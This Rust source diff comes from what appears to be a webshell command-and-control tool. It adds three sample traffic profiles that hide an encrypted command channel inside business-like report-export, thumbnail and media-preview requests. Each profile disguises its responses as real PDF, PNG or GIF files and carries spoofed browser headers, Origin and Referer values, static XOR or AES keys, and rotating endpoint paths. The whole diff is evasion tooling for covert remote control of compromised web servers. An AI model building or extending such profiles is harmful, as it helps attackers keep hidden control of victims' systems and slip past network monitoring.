@@ -49,19 +49,93 @@ fn summarize_profile(name: &str, body: &str) -> C2ProfileSummary {
     }
 }
 
-/// Stego-response sample (Godzilla-style image / PDF container on the response body).
-fn stego_profile(name: &str, response_chain: &str) -> C2ProfileDoc {
+/// Business-like PDF report export profile: JSON export request (AES-128 -> hex) with a
+/// real PDF-1.4 attachment response (base64 -> pdfstream). No `json` chain step is used,
+/// so no bind/password key appears in the request envelope.
+fn pdfstream_profile() -> C2ProfileDoc {
     C2ProfileDoc {
-        name: name.to_string(),
-        body: format!(
-            "name: {name}\n\
-             supportPayload:\n  - java\n\
-             requestEncryptionChain: \"xor->gzip->base64->json\"\n\
-             responseDecryptionChain: \"{response_chain}\"\n\
-             staticVars:\n  xorKey: \"689d8c242be5f6f0\"\n\
-             request:\n  requestMethod: POST\n  requestHeaders:\n    Content-Type: application/json\n  requestBody: \"@@@CHANNEL\"\n\
-             response:\n  responseCode: 200\n  responseBody: \"@@@CHANNEL\"\n"
-        ),
+        name: "pdfstream_stego".to_string(),
+        body: concat!(
+            "name: pdfstream_stego\n",
+            "supportPayload:\n  - java\n  - dotnet\n",
+            "requestEncryptionChain: \"aes128->hex\"\n",
+            "responseDecryptionChain: \"base64->pdfstream\"\n",
+            "staticVars:\n  aes128Key: \"d2f6a8b4c0e91537\"\n",
+            "basicConfig:\n  mergeBasicHeader: true\n  mergeResponseCookie: true\n  enabledBalanceUris: false\n",
+            "  uris:\n    - /api/report/export/pdf\n    - /bi/reports/download\n    - /api/v1/statement/export\n",
+            "request:\n  requestMethod: POST\n  requestBodyEnum: RAW\n  requestHeaders:\n",
+            "    User-Agent: \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36\"\n",
+            "    Accept: \"application/pdf,application/json;q=0.9,*/*;q=0.8\"\n",
+            "    Accept-Language: \"zh-CN,zh;q=0.9\"\n",
+            "    Content-Type: \"application/json;charset=UTF-8\"\n",
+            "    Origin: \"https://bi.example-corp.cn\"\n",
+            "    Referer: \"https://bi.example-corp.cn/report-center/list\"\n",
+            "    X-Requested-With: \"XMLHttpRequest\"\n",
+            "  requestBody: '{\"reportId\":\"RPT-2026-1224-001\",\"template\":\"monthly-settlement\",\"format\":\"pdf\",\"pageRange\":\"1-12\",\"clientVersion\":\"3.8.2\",\"digest\":\"@@@CHANNEL\"}'\n",
+            "response:\n  responseCode: 200\n  responseBody: \"@@@CHANNEL\"\n  responseHeaders:\n",
+            "    Content-Type: \"application/pdf\"\n",
+            "    Content-Disposition: \"attachment; filename=\\\"monthly-settlement-20261224.pdf\\\"\"\n",
+            "    Cache-Control: \"no-store\"\n",
+            "coreConfig:\n  enabledErrRetry: true\n  errRetryNum: 5\n",
+        ).to_string(),
+    }
+}
+
+/// Business-like image upload / thumbnail profile: JSON image payload (xor -> base64)
+/// answered with a real PNG image (base64 -> pngidat).
+fn pngidat_profile() -> C2ProfileDoc {
+    C2ProfileDoc {
+        name: "pngidat_stego".to_string(),
+        body: concat!(
+            "name: pngidat_stego\n",
+            "supportPayload:\n  - java\n  - dotnet\n",
+            "requestEncryptionChain: \"xor->base64\"\n",
+            "responseDecryptionChain: \"base64->pngidat\"\n",
+            "staticVars:\n  xorKey: \"5e9a1c3f7b2d4086\"\n",
+            "basicConfig:\n  mergeBasicHeader: true\n  mergeResponseCookie: true\n  enabledBalanceUris: false\n",
+            "  uris:\n    - /api/asset/thumbnail/render\n    - /api/image/watermark/apply\n    - /media-studio/preview/card\n",
+            "request:\n  requestMethod: POST\n  requestBodyEnum: RAW\n  requestHeaders:\n",
+            "    User-Agent: \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36\"\n",
+            "    Accept: \"image/png,image/*,*/*;q=0.8\"\n",
+            "    Accept-Language: \"zh-CN,zh;q=0.9\"\n",
+            "    Content-Type: \"application/json;charset=UTF-8\"\n",
+            "    Origin: \"https://media.example-corp.cn\"\n",
+            "    Referer: \"https://media.example-corp.cn/media-studio/index.html\"\n",
+            "  requestBody: '{\"assetId\":\"img-7f3c92d1a4\",\"scene\":\"thumbnail\",\"width\":640,\"height\":360,\"quality\":85,\"imageData\":\"@@@CHANNEL\"}'\n",
+            "response:\n  responseCode: 200\n  responseBody: \"@@@CHANNEL\"\n  responseHeaders:\n",
+            "    Content-Type: \"image/png\"\n",
+            "    Cache-Control: \"no-cache\"\n",
+            "coreConfig:\n  enabledErrRetry: true\n  errRetryNum: 5\n",
+        ).to_string(),
+    }
+}
+
+/// Business-like media preview profile: binary upload request (xor -> hex) answered
+/// with a GIF89a preview image (base64 -> gifdata).
+fn gifdata_profile() -> C2ProfileDoc {
+    C2ProfileDoc {
+        name: "gifdata_stego".to_string(),
+        body: concat!(
+            "name: gifdata_stego\n",
+            "supportPayload:\n  - java\n  - dotnet\n",
+            "requestEncryptionChain: \"xor->hex\"\n",
+            "responseDecryptionChain: \"base64->gifdata\"\n",
+            "staticVars:\n  xorKey: \"a7c3e9f1b5d20468\"\n",
+            "basicConfig:\n  mergeBasicHeader: true\n  mergeResponseCookie: true\n  enabledBalanceUris: false\n",
+            "  uris:\n    - /api/media/preview/frame\n    - /api/video/cover/generate\n    - /media-studio/player/thumb\n",
+            "request:\n  requestMethod: POST\n  requestBodyEnum: RAW\n  requestHeaders:\n",
+            "    User-Agent: \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36\"\n",
+            "    Accept: \"image/avif,image/webp,image/apng,image/gif,image/*,*/*;q=0.8\"\n",
+            "    Accept-Language: \"zh-CN,zh;q=0.9\"\n",
+            "    Content-Type: \"application/octet-stream\"\n",
+            "    Origin: \"https://media.example-corp.cn\"\n",
+            "    Referer: \"https://media.example-corp.cn/media-studio/player.html\"\n",
+            "  requestBody: \"@@@CHANNEL\"\n",
+            "response:\n  responseCode: 200\n  responseBody: \"@@@CHANNEL\"\n  responseHeaders:\n",
+            "    Content-Type: \"image/gif\"\n",
+            "    Cache-Control: \"no-cache\"\n",
+            "coreConfig:\n  enabledErrRetry: true\n  errRetryNum: 5\n",
+        ).to_string(),
     }
 }
 
@@ -81,9 +155,9 @@ pub(crate) fn sample_profiles() -> Vec<C2ProfileDoc> {
             )
             .to_string(),
         },
-        stego_profile("pngidat_stego", "base64->pngidat"),
-        stego_profile("gifdata_stego", "base64->gifdata"),
-        stego_profile("pdfstream_stego", "base64->pdfstream"),
+        pdfstream_profile(),
+        pngidat_profile(),
+        gifdata_profile(),
         business_profile(
             "biz_oa_attachment_upload",
             include_str!("../../../../assets/profiles/business/biz_oa_attachment_upload.yaml"),
